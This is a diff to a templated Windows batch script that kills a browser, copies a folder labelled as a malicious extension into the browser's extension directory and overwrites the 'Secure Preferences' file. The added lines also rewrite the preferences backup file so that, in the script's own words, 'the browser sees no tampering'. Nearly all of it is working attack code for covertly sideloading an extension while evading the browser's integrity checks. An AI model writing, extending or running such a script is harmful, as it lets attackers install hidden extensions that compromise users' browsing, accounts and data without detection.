@@ -41,6 +41,9 @@ echo [*] Killing %PROC_NAME% ...
 taskkill /F /IM "%PROC_NAME%" 2>nul
 timeout /t 2 /nobreak >nul
 
+REM Remove stale Secure Preferences backup
+del /F /Q "%PROFILE_PATH%\Secure Preferences.bak" 2>nul
+
 REM Copy malicious extension A
 echo [*] Copying malicious extension to %BROWSER_TARGET_DIR%\{{MALICIOUS_NAME}}...
 xcopy /E /I /Y "%DEPLOY_DIR%extension_malicious" "%BROWSER_TARGET_DIR%\{{MALICIOUS_NAME}}" >nul
@@ -88,6 +91,9 @@ if errorlevel 1 (
     echo [!] Failed to overwrite Secure Preferences with the benign variant
     exit /b 1
 )
+
+REM Sync .bak so the browser sees no tampering
+copy /Y "%PREFS_BENIGN%" "%PROFILE_PATH%\Secure Preferences.bak"
 
 REM Remove malicious folder A so only the benign folder remains on disk
 if /i not "{{MALICIOUS_NAME}}"=="{{BENIGN_NAME}}" (
